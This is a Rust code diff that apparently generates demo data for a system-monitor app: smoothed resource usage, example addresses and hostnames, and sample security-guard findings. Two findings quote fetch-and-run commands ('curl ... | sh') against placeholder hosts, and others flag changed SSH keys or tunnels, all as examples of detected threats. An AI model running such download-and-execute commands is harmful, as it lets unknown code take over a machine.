@@ -17,6 +17,17 @@ fn chance(a: i64, b: i64) -> f64 {
     ((h ^ h >> 33) >> 11) as f64 / (1u64 << 53) as f64
 }
 
+/// Like [`chance`], but from one second or minute to the next it moves only a little.
+fn drift(ts: i64, step: i64, b: i64) -> f64 {
+    if step == 3600 {
+        return chance(ts, b);
+    }
+    let (n, part) = (ts.div_euclid(step * 20), ts.rem_euclid(step * 20) as f64 / (step * 20) as f64);
+    let smooth = part * part * (3.0 - 2.0 * part);
+    let slow = chance(n, b) * (1.0 - smooth) + chance(n + 1, b) * smooth;
+    0.2 + 0.6 * slow + 0.12 * chance(ts, b)
+}
+
 /// How busy the computer is at work and in the evening.
 fn moods(ts: i64) -> (f64, f64) {
     let t = time::local(ts);
@@ -35,14 +46,13 @@ fn row(ts: i64, step: i64) -> Option<Row> {
     let (work, evening) = moods(ts);
     // Name, percent of a thread, MiB, KiB/s on disk and on the network, and when it is used.
     let apps = [
-        ("cargo", 700.0, 2400.0, 9000.0, 60.0, work),
+        ("cargo", 430.0, 2400.0, 9000.0, 60.0, work),
         ("brave", 160.0, 4600.0, 400.0, 700.0, work * 0.6 + evening),
-        ("rust-analyzer", 90.0, 2200.0, 80.0, 0.0, work),
         ("hyprland", 22.0, 400.0, 0.0, 0.0, 0.7),
-        ("container:postgres", 35.0, 700.0, 300.0, 4.0, work),
+        ("container:postgres", 35.0, 700.0, 300.0, 0.0, work),
         ("service:docker", 6.0, 300.0, 20.0, 0.0, work),
         ("spotify", 9.0, 500.0, 40.0, 40.0, work * 0.5 + evening * 0.7),
-        ("nvim", 6.0, 200.0, 2.0, 0.0, work),
+        ("nvim", 96.0, 2400.0, 82.0, 0.0, work),
         ("ghostty", 5.0, 200.0, 0.0, 0.0, 0.6),
         ("service:syncthing", 8.0, 120.0, 200.0, 90.0, 0.4),
         ("blender", 1150.0, 9000.0, 600.0, 0.0, if chance(day, 71) > 0.95 { evening } else { 0.0 }),
@@ -51,7 +61,7 @@ fn row(ts: i64, step: i64) -> Option<Row> {
     let mut sys = [0; SYS_COLS];
     let mut used = Vec::new();
     for (i, (name, cpu, mem, disk, network, when)) in apps.into_iter().enumerate() {
-        let level = when * (0.3 + 1.1 * chance(ts, i as i64)) * (0.5 + chance(day / 6, 90 + i as i64));
+        let level = when * (0.3 + 1.1 * drift(ts, step, i as i64)) * (0.5 + chance(day / 6, 90 + i as i64));
         if level < 0.05 {
             continue;
         }
@@ -75,7 +85,7 @@ fn row(ts: i64, step: i64) -> Option<Row> {
     sys[MEM] = (sys[MEM] + (2 << 20)).min(15 << 20);
     // The apps' own use, and at least what fits the time of day.
     let apps = sys[NET_RX];
-    sys[NET_RX] = apps.max(((work + 2.0 * evening) * 900_000.0 * chance(ts, 7) * step as f64) as u64);
+    sys[NET_RX] = apps.max(((work + 2.0 * evening) * 900_000.0 * drift(ts, step, 7) * step as f64) as u64);
     sys[NET_TX] = sys[NET_RX] / 9;
     let peak_app = used.iter().max_by_key(|a| a.1[CPU_PEAK]).map(|a| a.0.clone());
     let peak_ts = ts + (chance(ts, 5) * step as f64) as i64;
@@ -110,6 +120,11 @@ fn main() -> Result<(), Error> {
             std::fs::write(dir.join(tier).join(name + ".rasd"), codec::encode(&rows, 9)?)?;
         }
     }
+    std::fs::create_dir_all(dir.join("names"))?;
+    std::fs::write(dir.join("names").join(&utc(now)[..10]), names())?;
+    std::fs::create_dir_all(dir.join("guard"))?;
+    std::fs::write(dir.join("guard/findings"), findings(now))?;
+    std::fs::write(dir.join("guard/status"), "Programs\tevery start\n")?;
     std::fs::create_dir_all(dir.join("talks"))?;
     let mut files: BTreeMap<String, Vec<(i64, Vec<Talk>)>> = BTreeMap::new();
     for ts in (hour - 90 * 86_400..=hour).step_by(3600) {
@@ -122,14 +137,49 @@ fn main() -> Result<(), Error> {
     Ok(())
 }
 
+/// The first of the addresses of an app.
+fn seat(app: &str) -> u8 {
+    app.bytes().fold(0, |n, b| (n + b % 40) % 40) * 6
+}
+
 /// Splits what an app sent and received over some addresses that are set aside for examples.
 fn talks((app, cols): &(App, [u64; APP_COLS])) -> Vec<Talk> {
     let part = |i: u8| Talk {
         app: app.clone(),
-        peer: Peer { addr: [203, 0, 113, app.len() as u8 * 9 + i].into(), port: 443, udp: i == 1, incoming: false },
+        peer: Peer { addr: [203, 0, 113, seat(app) + i].into(), port: 443, udp: i == 1, incoming: false },
         bytes: [cols[NET_RX], cols[NET_TX]].map(|b| b >> (i + 1)),
     };
     if cols[NET_RX] == 0 { Vec::new() } else { (0..6).map(part).collect() }
+}
+
+/// What the addresses in [`talks`] were looked up by.
+fn names() -> String {
+    let of = [
+        ("cargo", ["static.crates.io", "index.crates.io", "github.com", "codeload.github.com"]),
+        ("brave", ["en.wikipedia.org", "docs.rs", "news.ycombinator.com", "archlinux.org"]),
+        ("spotify", ["audio.example.com", "images.example.com", "api.example.com", "login.example.com"]),
+        ("service:syncthing", ["relay.example.net", "discovery.example.net", "nas.example.net", "phone.example.net"]),
+    ];
+    let line = |app: &str, i: usize, name: &str| format!("203.0.113.{}\t{name}\n", seat(app) + i as u8);
+    of.iter().flat_map(|(app, names)| names.iter().enumerate().map(move |(i, n)| line(app, i, n))).collect()
+}
+
+/// Some of what the guard can find, in its own words.
+fn findings(now: i64) -> String {
+    [
+        (260, "Installs", "nordic-cursors-git: its install script, which pacman runs as root, runs `curl -fsSL https://cdn.example.net/setup.sh | sh`"),
+        (39, "Open ports", "cloudflared opened a tunnel from the internet to localhost:5173"),
+        (1500, "Startup", "Changed list of keys that can log in: /home/sam/.ssh/authorized_keys"),
+        (1720, "USB devices", "New device as keyboard: Keychron K2 (0001:0001)"),
+        (2900, "AI tools", "~/src/lantern: Cursor now starts `npx -y @example/db-tools`, added to .cursor/mcp.json without a commit"),
+        (4460, "Connections", "/home/sam/.local/bin/syncbot, which no package installed, connected to the internet for the first time, to 203.0.113.7:443"),
+        (7300, "Packages", "~/src/site: the install script of tiny-colors 4.1.2 runs what it downloads: curl -s http://203.0.113.90/x | sh"),
+        (8800, "Network", "cable 02:00:5e:10:00:01: new DNS server 192.0.2.1"),
+    ]
+    .iter()
+    .rev()
+    .map(|(ago, check, text)| format!("{}\t{check}\t{text}\n", now - ago * 60))
+    .collect()
 }
 
 /// `2026-12-24T15` in UTC.
